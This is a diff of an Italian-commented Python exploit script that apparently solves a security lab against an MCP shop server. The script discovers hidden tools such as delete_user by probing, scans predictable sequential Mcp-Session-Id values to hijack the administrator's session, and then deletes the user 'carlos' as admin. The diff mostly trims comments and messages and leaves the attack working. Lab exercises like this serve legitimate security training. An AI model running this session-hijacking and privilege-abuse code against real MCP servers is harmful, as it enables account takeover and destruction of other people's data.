@@ -108,7 +108,7 @@ def rpc_tools_call(name, arguments, rid=3):
 
 
 def describe_tools(tools):
-    """Rappresentazione leggibile di nome/descrizione/parametri di ogni tool, per debug."""
+    """Formatta nome, descrizione e parametri dei tool per diagnostica di errore."""
     lines = []
     for t in tools:
         params = sorted((t.get("inputSchema") or {}).get("properties", {}).keys())
@@ -119,16 +119,9 @@ def describe_tools(tools):
 
 
 def find_tool(tools, keywords, required_params=None, any_of_params=None):
-    """Individua il tool più adatto cercando le keyword nel nome/descrizione e
-    verificando (se richiesto) i parametri dello schema, invece di fare
-    affidamento su un nome di tool hardcoded.
+    """Seleziona il tool più adatto da tools/list per keyword e parametri richiesti.
 
-    tools: lista di oggetti tool da tools/list (ognuno con name/description/inputSchema).
-    keywords: termini (case-insensitive) da cercare in nome e descrizione.
-    required_params: parametri che lo schema del tool DEVE esporre tutti.
-    any_of_params: gruppi di nomi alternativi di cui lo schema deve avere almeno
-        un membro per gruppo (es. [["username", "user", "account_id"]]), utile
-        quando non si conosce il nome esatto del parametro.
+    any_of_params accetta gruppi di nomi alternativi (almeno uno presente per gruppo).
     """
     keywords = [k.lower() for k in keywords]
     required_params = required_params or []
@@ -161,23 +154,18 @@ def find_tool(tools, keywords, required_params=None, any_of_params=None):
     best_score = candidates[0][0]
     best = sorted(name for score, name in candidates if score == best_score)
     if len(best) > 1:
-        print(f"    [!] Più tool candidati a pari punteggio: {best} -> uso '{best[0]}'")
+        print(f"    [!] Più candidati ({best}), selezionato '{best[0]}'")
     return best[0]
 
 
 def extract_tool_names(text):
-    """Estrae identificatori snake_case plausibili (nomi di tool) da un testo
-    libero, come il campo 'instructions' restituito da initialize. Serve per i
-    tool volutamente nascosti da tools/list (vedi Lab 3: 'hidden tools are not
-    restricted tools') ma comunque richiamabili per nome con tools/call."""
+    """Estrae nomi di tool in snake_case da testo libero (es. 'instructions' di initialize)."""
     return set(re.findall(r"\b[a-z][a-z0-9]*(?:_[a-z0-9]+)+\b", text or ""))
 
 
 def error_signature(parsed, probed_name):
-    """Forma strutturale (tipo di errore, codice JSON-RPC, messaggio con il nome
-    del tool rimosso) di una risposta tools/call, per poterla confrontare con
-    quella di un nome di tool sicuramente inesistente senza indovinare il testo
-    esatto usato da QUESTO server per dire 'tool sconosciuto'."""
+    """Normalizza una risposta tools/call (tipo, codice e messaggio) sostituendo il
+    nome del tool con '<tool>', per confrontarla con la baseline di tool inesistente."""
     err = parsed.get("error")
     result = parsed.get("result")
     if err:
@@ -192,21 +180,14 @@ def error_signature(parsed, probed_name):
 
 
 def get_unknown_tool_baseline(session, base, sid):
-    """Chiama un nome di tool sicuramente inventato per scoprire dal vivo, su
-    QUESTO server, come si presenta la risposta 'tool sconosciuto' — invece di
-    assumere un testo fisso come 'not found' (che darebbe falsi positivi: un
-    tool esistente ma chiamato su un utente inesistente può rispondere anch'esso
-    con qualcosa tipo 'User not found')."""
+    """Ricava la risposta tipica del server per un tool inesistente tramite nome fittizio."""
     bogus_name = "definitely_not_a_real_tool_zzz123"
     _, parsed = mcp(session, base, rpc_tools_call(bogus_name, {}, rid=98), sid=sid)
     return error_signature(parsed, bogus_name)
 
 
 def probe_tool_exists(session, base, sid, name, baseline, probe_args=None):
-    """Prova a chiamare 'name' con argomenti minimi (mai per eseguire l'azione
-    reale) e confronta la forma della risposta con la baseline 'tool
-    sconosciuto': se è identica, il tool non esiste; se è diversa (es. errore
-    sul parametro, o nessun errore), il server lo ha riconosciuto -> esiste."""
+    """Verifica con argomenti innocui se un tool nascosto è riconosciuto dal server."""
     _, parsed = mcp(session, base, rpc_tools_call(name, probe_args or {}, rid=99), sid=sid)
     return error_signature(parsed, name) != baseline
 
@@ -220,13 +201,7 @@ def find_tool_or_hidden(
     probe=None,
     known_candidates=None,
 ):
-    """Come find_tool, ma se nessun tool esposto da tools/list combacia prova,
-    in ordine: (1) un nome nascosto citato nel testo di 'instructions' di
-    initialize; (2) se instructions non aiuta (es. vuoto, come qui) e viene
-    fornita una funzione 'probe' più una lista di candidati plausibili,
-    verifica dal vivo — senza eseguire l'azione reale — se uno di quei nomi
-    esiste davvero sul server, invece di chiamarlo alla cieca.
-    """
+    """Cerca un tool in tools/list; in alternativa nelle instructions o tramite probe."""
     try:
         return find_tool(tools, keywords, required_params, any_of_params)
     except RuntimeError as exc:
@@ -240,10 +215,7 @@ def find_tool_or_hidden(
         )
         scored = [n for n in scored if any(kw in n.lower() for kw in keywords)]
         if scored:
-            print(
-                f"    [!] Tool non esposto da tools/list (nascosto): uso '{scored[0]}' "
-                f"trovato nelle instructions di initialize: {instructions!r}"
-            )
+            print(f"    [*] Tool nascosto da instructions: '{scored[0]}'")
             return scored[0]
 
         if probe and known_candidates:
@@ -251,22 +223,17 @@ def find_tool_or_hidden(
                 if name in visible_names:
                     continue
                 if probe(name):
-                    print(
-                        f"    [!] instructions vuote/inutili: verificato dal vivo (probe "
-                        f"non distruttiva) che il tool nascosto '{name}' esiste -> lo uso"
-                    )
+                    print(f"    [*] Tool nascosto confermato via probe: '{name}'")
                     return name
 
         raise RuntimeError(
-            f"{exc}\n    Nessun nome plausibile nelle instructions di initialize "
-            f"({instructions!r}) né tra i candidati noti verificati dal vivo."
+            f"{exc}\n    Nessun nome plausibile nelle instructions "
+            f"né tra i candidati verificati."
         ) from exc
 
 
 def list_tools(session, base, api_key, sid):
-    """Recupera la lista dei tool provando prima solo la sessione (il modello di
-    fiducia di questo lab), poi come fallback sessione+token e solo token, così
-    un'eventuale richiesta rifiutata non lascia silenziosamente una lista vuota."""
+    """Recupera i tool da tools/list provando in ordine sid, sid+auth e auth."""
     attempts = [
         ("sid", {"sid": sid}),
         ("sid+auth", {"sid": sid, "auth": api_key}),
@@ -279,17 +246,13 @@ def list_tools(session, base, api_key, sid):
         if tools:
             return tools
         last_raw = (label, resp.status_code, parsed)
-    label, status, parsed = last_raw
-    print(
-        f"    [!] tools/list non ha restituito tool (ultimo tentativo: {label}, "
-        f"HTTP {status}): {json.dumps(parsed)[:300]}"
-    )
+    label, status, _ = last_raw
+    print(f"    [!] tools/list vuoto ({label}, HTTP {status})")
     return []
 
 
 def account_username(session, base, sid, account_tool):
-    """Recupera lo username associato a un Mcp-Session-Id tramite il tool 'account
-    details' individuato dinamicamente, oppure None."""
+    """Restituisce lo username associato a Mcp-Session-Id tramite il tool di profilo, o None."""
     resp, parsed = mcp(
         session, base, rpc_tools_call(account_tool, {}, rid=9), sid=sid
     )
@@ -317,8 +280,7 @@ def main():
 
     s = requests.Session()
 
-    # Passo 1: autenticazione web, recupero API key e inizializzazione della sessione MCP.
-    print("[*] Login web come", args.user, "...")
+    # Passo 1: login web, recupero API key e inizializzazione della sessione MCP.
     web_login(s, base, args.user, args.password)
     api_key = read_api_key(s, base)
 
@@ -328,31 +290,17 @@ def main():
         print("[!] Il server non ha restituito Mcp-Session-Id.")
         return
     my_sid = int(my_sid)
-    print(
-        f"    La nostra Mcp-Session-Id: {my_sid}  (numero sequenziale -> prevedibile)"
-    )
+    print(f"[*] Login come '{args.user}', Mcp-Session-Id: {my_sid}")
     instructions = init_parsed.get("result", {}).get("instructions", "")
-    if instructions:
-        print(f"    instructions di initialize: {instructions!r}")
 
-    # Passo 1bis: enumerazione dei tool ed individuazione dinamica di quelli serviti
-    # (account details e delete user), senza nomi hardcoded. Un account cliente
-    # normale non vede "delete_user" in tools/list (è un tool riservato allo
-    # staff, nascosto ma non protetto — vedi Lab 3): se non compare tra i tool
-    # visibili, lo si cerca tra i nomi citati nelle instructions di initialize.
+    # Passo 2: enumerazione dei tool e ricerca di quelli necessari (anche se nascosti).
     tools = list_tools(s, base, api_key, my_sid)
-    print(f"    tool esposti: {[t['name'] for t in tools]}")
-    # Il tool "account details" non richiede parametri (restituisce l'identità
-    # legata alla sessione corrente), quindi qui si cerca solo per keyword.
-    # Keyword tenute specifiche (niente "user"/"me" generici) per non confondersi
-    # con il tool di delete, che contiene "user" nel nome.
+    print(f"[*] Tool esposti: {[t['name'] for t in tools]}")
+    # Keyword specifiche per il tool di profilo, evitando termini generici come "user".
     account_tool = find_tool_or_hidden(
         tools, instructions, ["account", "profile", "whoami", "detail", "info"]
     )
-    # Candidati noti dal nostro stesso report (lab 1-4 sullo stesso server
-    # "shop-mcp"): usati solo come lista da VERIFICARE dal vivo con una probe
-    # non distruttiva quando tools/list e le instructions non bastano, mai
-    # chiamati alla cieca.
+    # Candidati noti usati come fallback solo se confermati da una probe non distruttiva.
     known_delete_candidates = [
         "delete_user", "remove_user", "delete_customer", "remove_customer",
         "ban_user", "delete_account",
@@ -363,67 +311,53 @@ def main():
         instructions,
         ["delete", "remove", "ban", "user", "account"],
         any_of_params=[["username", "user", "account_id", "id"]],
-        # Niente argomenti vuoti: se "username" fosse opzionale con default
-        # "il proprio account" (come update_email nel Lab 2), una probe con {}
-        # rischierebbe di cancellare per sbaglio l'account con cui si è loggati.
-        # Si passa quindi un nome utente chiaramente inesistente: se il tool
-        # esiste ma l'utente non c'è, l'errore resta "utente non trovato" e
-        # non tocca nessun account reale.
+        # Passa un username inesistente anziché {} per evitare effetti collaterali
+        # qualora il parametro fosse opzionale con default sull'utente corrente.
         probe=lambda name: probe_tool_exists(
             s, base, my_sid, name, unknown_baseline,
             probe_args={"username": "__probe_nonexistent_user__"},
         ),
         known_candidates=known_delete_candidates,
     )
-    print(f"    tool individuati: account='{account_tool}' delete='{delete_tool}'")
+    print(f"    tool individuati: account='{account_tool}', delete='{delete_tool}'")
 
-    # Passo 2: verifica dell'autenticazione basata sul solo Mcp-Session-Id.
-    print(
-        f"\n[*] Verifica auth-solo-sessione ({account_tool} senza Authorization):"
-    )
+    # Passo 3: verifica dell'autenticazione basata sul solo Mcp-Session-Id.
     me = account_username(s, base, my_sid, account_tool)
     bogus = account_username(s, base, 100000, account_tool)
-    print(
-        f"    nostra session ID  -> utente: {me}   (il server si fida della sola sessione)"
-    )
-    print(f"    session ID fasulla -> utente: {bogus} (sessione non valida)")
+    print(f"[*] Test auth solo sessione ({account_tool} senza Authorization):")
+    print(f"    sid={my_sid} -> {me}")
+    print(f"    sid=100000 -> {bogus}")
 
-    # Passo 3: ricerca a ritroso del session ID associato all'amministratore.
-    print(f"\n[*] Fuzzing delle session ID da {my_sid - 1} a {my_sid - args.range} ...")
+    # Passo 4: scansione a ritroso dei session ID per individuare quello di administrator.
+    print(f"[*] Scansione session ID da {my_sid - 1} a {my_sid - args.range} ...")
     admin_sid = None
     for sid in range(my_sid - 1, my_sid - args.range - 1, -1):
         user = account_username(s, base, sid, account_tool)
         if user and user != args.user:
-            print(f"    sessione attiva {sid} -> {user}")
+            print(f"    sid={sid} -> {user}")
         if user == "administrator":
             admin_sid = sid
             break
 
     if admin_sid is None:
-        print("[!] Nessuna sessione 'administrator' trovata — aumenta --range.")
+        print("[!] Sessione 'administrator' non trovata — aumenta --range.")
         return
-    print(f"[+] Trovata la session ID dell'amministratore: {admin_sid}")
+    print(f"[+] Sessione administrator trovata: sid={admin_sid}")
 
-    # Passo 4: rimozione dell'utente target utilizzando il session ID individuato.
-    print(
-        f"\n[*] {delete_tool}(carlos) con Mcp-Session-Id={admin_sid} e NESSUN Authorization ..."
-    )
+    # Passo 5: eliminazione dell'utente target impersonando l'amministratore via session ID.
     _, res = mcp(
         s,
         base,
         rpc_tools_call(delete_tool, {"username": "carlos"}, rid=4),
         sid=admin_sid,
     )
-    print(f"    risposta del tool: {tool_text(res)}")
+    print(f"[*] {delete_tool}('carlos') con sid={admin_sid} -> {tool_text(res)}")
 
     status = lab_status(s, base)
-    print(f"[+] Stato del lab: {status}")
     if status == "solved":
-        print(
-            "\n==> LAB 5 RISOLTO: carlos eliminato impersonando l'admin via session ID."
-        )
+        print("[+] carlos eliminato -> LAB 5 RISOLTO")
     else:
-        print("\n[!] Lab non ancora 'solved' — verifica manualmente.")
+        print(f"[!] Stato lab: {status}")
 
 
 if __name__ == "__main__":
